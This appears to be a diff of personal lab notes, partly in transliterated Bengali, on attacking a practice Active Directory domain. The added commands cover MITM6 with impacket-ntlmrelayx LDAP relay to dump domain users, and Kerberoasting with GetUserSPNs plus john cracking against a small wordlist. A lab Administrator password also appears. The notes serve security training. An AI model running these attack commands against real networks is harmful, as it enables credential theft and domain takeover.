@@ -80,6 +80,7 @@ hashcat -m 5600 hash.txt password.txt
 --Bash
 
 echo "192.168.10.2" > target.txt
+
 cat target.txt
 
 sudo nano /etc/responder/Responder.conf
@@ -123,48 +124,123 @@ net start lanmanserver
 
 nmap -p 445 192.168.10.2
 
----##**MITM6**
+
+
+
+
+
+
+---##**MITM6**##--
+
 
 Sudo apt update
 
+
 sudo apt install mitm6 -y
 
-**kali**
-Bash
+
+##**kali**
+
+
 sudo mitm6 -i eth0 -d lopa.com
 
 
-**new terminal**
+
+##**new terminal**
+
 sudo impacket-ntlmrelayx -t ldap://192.168.10.1 -wh lopa.com --no-acl --no-da -l /home/kali/Desktop/loot
+
+
 
 
 sudo impacket-ntlmrelayx -t ldap://192.168.10.1 -wh lopa.com --no-acl -l loot
 
-**client10**
+
+##**client10**
+
+#cmd
 
 ipconfig /renew6
 
-**Windows 10-e Microsoft Edge**
 
-Plaintext
+##**Windows 10-e Microsoft Edge**
+
+
+
 http://server1.lopa.com
 
-check
+
+#check
+
 cd ~/Desktop/loot 
+
 
 ls -la
 
+
 firefox domain_users.html domain_groups.html &
 
-**loot folder**
+
+##**loot folder**
+
 domain_users.html
 
-**kali Terminal 2-te --no-da diye command-ta chalan:**
+
+##**kali Terminal 2-te --no-da diye command-ta chalan:**
+
 
 sudo impacket-ntlmrelayx -t ldap://192.168.10.1 -wh lopa.com --no-acl --no-da -l /home/kali/Desktop/loot
 
-Plaintext
+
+#Plaintext
+
 http://portal.lopa.com
+
+
+
+## **Kerberoasting Attack** ##
+
+
+##PowerShell
+
+New-ADUser -Name "SQL Service Acc" -SamAccountName "sqlservice" -UserPrincipalName 
+
+
+setspn -a MSSQLSvc/sql.lopa.com:1433 sqlservice
+
+
+##Kali
+
+#date time fixed
+
+
+sudo timedatectl set-ntp false
+
+sudo date -s "2026-12-11 20:41:00"
+
+
+cd /home/kali/Desktop
+
+impacket-GetUserSPNs lopa.com/Administrator:'poi*8' -dc-ip 192.168.10.1 -request -outputfile kerberoast-hashes.txt
+
+cat kerberoast-hashes.txt
+
+
+nano password.txt
+
+
+pass
+
+Password123!
+
+poi*8
+
+xyz123
+
+
+john --format=krb5tgs --wordlist=password.txt kerberoast-hashes.txt
+
+john --show kerberoast-hashes.txt
 
 
 
